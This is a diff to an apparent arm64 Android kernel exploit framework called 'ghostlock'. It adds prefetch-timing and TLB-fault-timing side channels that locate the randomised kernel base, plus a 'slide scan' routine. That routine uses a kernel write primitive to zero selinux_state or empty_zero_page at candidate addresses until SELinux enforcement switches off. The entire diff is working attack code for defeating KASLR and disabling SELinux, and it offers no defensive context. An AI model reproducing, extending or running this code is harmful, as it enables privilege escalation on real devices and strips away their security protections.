@@ -26,13 +26,22 @@
 #include "support/fatal_error.hpp"
 #include "support/run_state.hpp"
 
+#include <sys/mman.h>
 #include <unistd.h>
 
 #include <array>
 #include <cstdint>
+#include <cstdlib>
+#include <signal.h>
+#include <setjmp.h>
 #include <optional>
 #include <string_view>
 #include <utility>
+
+namespace ghostlock::route {
+    extern uintptr_t g_slide_tree_target;
+    extern uintptr_t g_slide_pi_target;
+}
 
 namespace ghostlock::session::backend {
     namespace {
@@ -378,6 +387,248 @@ namespace ghostlock::session::backend {
             }
         }
 
+        /* arm64 prefetch timing: a PRFM to a mapped kernel VA retires faster than
+         * to an unmapped one. Scans the KASLR image window (link base ..
+         * KIMAGE_TEXT_BASE) and returns the lowest-latency 2MB slot. */
+        /* A mapped address fills the TLB on the first PRFM, so the rest of the
+         * loop is cheap; an unmapped one walks the tables every time. The loop
+         * makes the difference far larger than the counter granularity. */
+        static uint64_t slide_prefetch_once(uintptr_t addr) {
+            uint64_t t0, t1;
+            __asm__ volatile ("isb; mrs %0, cntvct_el0" : "=r"(t0));
+            __asm__ volatile ("prfm pldl1keep, [%0]" :: "r" (addr));
+            __asm__ volatile ("dsb sy; isb; mrs %0, cntvct_el0" : "=r"(t1));
+            return t1 - t0;
+        }
+
+        static void slide_prefetch_dbg(uintptr_t a) {
+            uint64_t t[128];
+            for (int32_t i = 0; i < 128; i++) t[i] = slide_prefetch_once(a);
+            for (int32_t i = 1; i < 128; i++)
+                for (int32_t j = i; j > 0 && t[j - 1] > t[j]; j--) {
+                    const uint64_t x = t[j]; t[j] = t[j - 1]; t[j - 1] = x;
+                }
+            pr_info("PREFDBG %016zx min=%llu p25=%llu med=%llu p75=%llu max=%llu\n",
+                    (size_t) a, (unsigned long long) t[0], (unsigned long long) t[32],
+                    (unsigned long long) t[64], (unsigned long long) t[96],
+                    (unsigned long long) t[127]);
+        }
+
+        static uintptr_t slide_prefetch_scan() {
+            /* virtual slide window: link base -> KIMAGE_TEXT_BASE, 2MB steps */
+            const uintptr_t lo = kernel::KIMAGE_TEXT_BASE - 0x70000000ULL;
+            const uintptr_t hi = kernel::KIMAGE_TEXT_BASE;
+            uintptr_t best = 0;
+            uint64_t best_score = ~0ULL;
+            for (uintptr_t a = lo; a < hi; a += 0x200000ULL) {
+                uint64_t min = ~0ULL;
+                for (int32_t i = 0; i < 5; i++) {
+                    const uint64_t t = slide_prefetch_once(a);
+                    if (t < min) min = t;
+                }
+                if (min < best_score) {
+                    best_score = min;
+                    best = a;
+                    pr_info("slide prefetch lead %016zx score=%llu\n",
+                            (size_t) a, (unsigned long long) min);
+                }
+            }
+            pr_success("slide prefetch best=%016zx score=%llu (link=%016zx max=%016zx)\n",
+                       (size_t) best, (unsigned long long) best_score,
+                       (size_t) lo, (size_t) hi);
+            return best;
+        }
+
+        /* Fresh read-only anonymous mapping; non-zero means empty_zero_page was
+         * overwritten by the write primitive. */
+        static bool zero_page_is_poisoned() {
+            void *p = mmap(nullptr, 4096, PROT_READ, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+            if (p == MAP_FAILED) return false;
+            const uint64_t v = *static_cast<volatile uint64_t *>(p);
+            munmap(p, 4096);
+            return v != 0;
+        }
+
+        /* EL0 fault-path timing (kasld arm64_tlb_fault_timing): a store to a
+         * mapped kernel address raises a permission fault after the walk, an
+         * unmapped one aborts early. Minimum over a run; clock_gettime only. */
+        static sigjmp_buf g_tlb_jb;
+
+        static void tlb_on_fault(int) { siglongjmp(g_tlb_jb, 1); }
+
+        static double tlb_now_ns() {
+            struct timespec t;
+            clock_gettime(CLOCK_MONOTONIC, &t);
+            return static_cast<double>(t.tv_sec) * 1e9 +
+                   static_cast<double>(t.tv_nsec);
+        }
+
+        static double tlb_probe(uintptr_t addr, int32_t iters) {
+            volatile unsigned char *p = reinterpret_cast<volatile unsigned char *>(addr);
+            volatile double best = 0.0;
+            for (int32_t i = 0; i < iters; i++) {
+                const double t0 = tlb_now_ns();
+                if (sigsetjmp(g_tlb_jb, 1) == 0) {
+                    *p = 'k';
+                    (void) (*p + 1);
+                }
+                const double t1 = tlb_now_ns();
+                if (i == 0 || t1 - t0 < best) best = t1 - t0;
+            }
+            return best;
+        }
+
+        static void tlb_dbg(const char *spec) {
+            const uintptr_t a = strtoull(spec, nullptr, 16);
+            struct sigaction sa{};
+            sa.sa_handler = tlb_on_fault;
+            sa.sa_flags = SA_NODEFER;
+            sigaction(SIGSEGV, &sa, nullptr);
+            cpu_set_t set;
+            CPU_ZERO(&set);
+            CPU_SET(0, &set);
+            sched_setaffinity(0, sizeof(set), &set);
+            for (int32_t rep = 0; rep < 3; rep++) {
+                const double un = tlb_probe(0xffffffb000000000ULL, 400);
+                const double ca = tlb_probe(a, 400);
+                const double lm = tlb_probe(0xffffff8001000000ULL, 400);
+                pr_info("TLBDBG unmapped=%.0f cand=%.0f linearmap=%.0f\n",
+                        un, ca, lm);
+            }
+        }
+
+        /* Local probe: sweep candidate kernel_phys_load values with one sprayed
+         * page and fire the erase at selinux_state for each. A hit flips
+         * /sys/fs/selinux/enforce; misses are harmless. Set GL_SLIDE_SCAN to
+         * "<start>:<end>:<step>" (hex, inclusive start). */
+        template <class M>
+        Status slide_scan(ExploitSession &session, const char *spec) {
+            const uintptr_t start = strtoull(spec, nullptr, 16);
+            const char *colon = strchr(spec, ':');
+            if (!colon) return 0;
+            const uintptr_t end = strtoull(colon + 1, nullptr, 16);
+            const char *colon2 = strchr(colon + 1, ':');
+            if (!colon2) return 0;
+            const uintptr_t step = strtoull(colon2 + 1, nullptr, 16);
+            if (!step) return 0;
+
+            /* GL_SLIDE_ZERO probes empty_zero_page: a miss lands in late .bss
+             * (safe), a hit makes fresh anonymous reads return the written
+             * pointer instead of 0. Otherwise probe selinux_state itself. */
+            const uintptr_t off =
+                    (getenv("GL_SLIDE_ZERO")
+                         ? ghostlock::profile::empty_zero_page()
+                         : ghostlock::profile::selinux_enforcing()) -
+                    kernel::KIMAGE_TEXT_BASE;
+            uintptr_t phys_offset = session.addresses.phys_offset;
+            const bool virt = getenv("GL_SLIDE_VIRT") != nullptr;
+            const uintptr_t vbase_env = getenv("GL_KERNEL_VBASE")
+                                                ? strtoull(getenv("GL_KERNEL_VBASE"), nullptr, 16)
+                                                : 0;
+            auto direct_of = [&](uintptr_t load) {
+                if (vbase_env) return static_cast<uintptr_t>(vbase_env + (load - 0xa8000000ULL) + off);
+                if (virt) return kernel::KIMAGE_TEXT_BASE + off;
+                return (load + off - phys_offset) | kernel::P0_PAGE_OFFSET;
+            };
+
+            attack::slab_drain();
+            memory::WriteRequest probe = memory::WriteRequest::make(
+                direct_of(start), memory::WriteMode::Zero, false);
+            (session.heap.current.base) = support::prepare_good_kernel_page(probe);
+            if (!(session.heap.current.base)) {
+                pr_warning("slide scan: prepare_kernel_page failed\n");
+                return 0;
+            }
+            uintptr_t s0 = start, e0 = end, leak_center = 0;
+            if (getenv("GL_SLIDE_LEAK")) {
+                /* The leaked page is at PAGE_OFFSET + phys_mm - memstart; assume
+                 * the mm slab page is near 0xb8000000 and aim the scan at
+                 * image_phys - memstart, widened for the slab's spread. */
+                const uintptr_t phys_mm = 0xb8000000ULL;
+                phys_offset = phys_mm - ((session.heap.current.base) - kernel::P0_PAGE_OFFSET);
+                const uintptr_t c = 0xa8000000ULL - phys_offset;
+                /* The image base is 2MB-aligned in physical space, so phase the
+                 * grid to that alignment: (candidate + memstart) % 2MB == 0. */
+                const uintptr_t align = 0x200000ULL;
+                const uintptr_t phase =
+                        (align - ((c - 0x2800000ULL + phys_offset) % align)) % align;
+                /* walk upward only: a crash means the base is above the probe,
+                 * and the last ~1MB below the base is .bss, i.e. safe. */
+                if (getenv("GL_SLIDE_DOWN")) {
+                    s0 = c + phase - 0x2800000ULL;
+                    e0 = c + phase;
+                } else {
+                    s0 = c + phase;
+                    e0 = c + phase + 0x2800000ULL;
+                }
+                leak_center = 0;
+                session.addresses.phys_offset = phys_offset;
+                pr_success("slide leak: mm=%016zx memstart=%016zx center=%016zx\n",
+                           (size_t) (session.heap.current.base), (size_t) phys_offset,
+                           (size_t) c);
+            }
+            pr_success("slide scan: page=%016zx start=%016zx end=%016zx step=%016zx\n",
+                       (size_t) (session.heap.current.base), (size_t) s0,
+                       (size_t) e0, (size_t) step);
+
+            const bool down = e0 < s0;
+            const uintptr_t zero_off = ghostlock::profile::empty_zero_page() -
+                                       kernel::KIMAGE_TEXT_BASE;
+            auto zero_of = [&](uintptr_t load) {
+                if (vbase_env) return static_cast<uintptr_t>(vbase_env + zero_off);
+                return virt ? kernel::KIMAGE_TEXT_BASE + zero_off
+                            : ((load + zero_off - phys_offset) | kernel::P0_PAGE_OFFSET);
+            };
+            /* Two candidates per route: tree -> one, pi -> the other. The oracle
+             * alternates, so a hit names exactly one of the pair. */
+            const uintptr_t span = down ? s0 - e0 : e0 - s0;
+            const uintptr_t half = getenv("GL_SLIDE_SAFE") ? 0 : span / 2;
+            for (uintptr_t k = 0; k <= 256; k++) {
+                uintptr_t a;
+                if (leak_center) {
+                    /* nearest-first: 0, -1, +1, -2, +2, ... (2MB grid) */
+                    const intptr_t d = (k & 1) ? (intptr_t) ((k + 1) / 2)
+                                               : -(intptr_t) (k / 2);
+                    a = leak_center + (uintptr_t) (d * (intptr_t) step);
+                    if (a < s0 || a > e0) continue;
+                } else {
+                    a = s0 + (k * step);
+                    if (down ? (a > s0 || a < e0) : (a > e0)) break;
+                }
+                const uintptr_t b = down ? a - half : a + half;
+                const bool b_valid = down ? (b >= e0) : (b <= e0);
+                const bool safe = getenv("GL_SLIDE_SAFE") != nullptr;
+                const bool a_zero = safe || ((a / step) & 1) == 0;
+                const uintptr_t zero_c = a_zero ? a : b;
+                const uintptr_t enforce_c = a_zero ? b : a;
+                /* Safe mode writes only empty_zero_page on both nodes: a hit
+                 * then never panics, so the report is never lost to the crash
+                 * that selinux_state can cause. */
+                route::g_slide_tree_target =
+                        safe ? zero_of(a) : zero_of(zero_c);
+                route::g_slide_pi_target = safe ? zero_of(a) : direct_of(enforce_c);
+                pr_info("SLIDE TRY %016zx,%016zx\n", (size_t) zero_c,
+                        (size_t) enforce_c);
+                memory::WriteRequest request = memory::WriteRequest::make(
+                    direct_of(a), memory::WriteMode::Zero, false);
+                if (route::middleware::run_middleware_route(session, request)) {
+                    if (zero_page_is_poisoned()) {
+                        pr_success("SLIDE HIT kernel_phys_load=%016zx (zero)\n",
+                                   (size_t) zero_c);
+                        return 1;
+                    }
+                    if (!getenv("GL_SLIDE_SAFE") && attack::check_selinux_off()) {
+                        pr_success("SLIDE HIT kernel_phys_load=%016zx (enforce)\n",
+                                   (size_t) enforce_c);
+                        return 1;
+                    }
+                }
+                if (!b_valid || getenv("GL_SLIDE_STOP")) break;
+            }
+            pr_warning("slide scan exhausted\n");
+            return 0;
+        }
+
         /* Stage: W1 SELinux plus the middleware-specific scratch / resident repair. */
         template <class M>
         StageResult w1(ExploitSession &session) {
@@ -387,6 +638,27 @@ namespace ghostlock::session::backend {
             if (!selinux_ok) {
                 if (!attack::enforce_readable()) {
                     pr_warning("SELinux enforce unreadable; assuming enforcing and running W1\n");
+                }
+                if (const char *dbg = getenv("GL_SLIDE_PREFDBG")) {
+                    slide_prefetch_dbg(strtoull(dbg, nullptr, 16));
+                    if (session.heap.current.base) {
+                        slide_prefetch_dbg(session.heap.current.base);
+                        slide_prefetch_dbg(session.heap.current.base + 0x1000);
+                    }
+                    slide_prefetch_dbg(0xffffffb000000000ULL); /* below PAGE_OFFSET: unmapped */
+                    slide_prefetch_dbg(kernel::KIMAGE_TEXT_BASE - 0x10000000ULL);
+                }
+                if (const char *tb = getenv("GL_TLBDBG")) { tlb_dbg(tb); }
+                if (getenv("GL_SLIDE_PREFETCH")) {
+                    const uintptr_t va = slide_prefetch_scan();
+                    const uintptr_t slide = va - (kernel::KIMAGE_TEXT_BASE - 0x70000000ULL);
+                    pr_success("SLIDE PREFETCH candidate va=%016zx slide=%016zx\n",
+                               (size_t) va, (size_t) slide);
+                    if (getenv("GL_SLIDE_ONLY")) return StageResult::Done;
+                }
+                if (const char *scan_spec = getenv("GL_SLIDE_SCAN")) {
+                    if (slide_scan<M>(session, scan_spec)) return StageResult::Done;
+                    if (getenv("GL_SLIDE_ONLY")) return StageResult::Done;
                 }
                 attack::timer_mark("pre-W1 drain");
                 uint32_t w1_attempts = g_exploit_session.profile.w1_attempts();
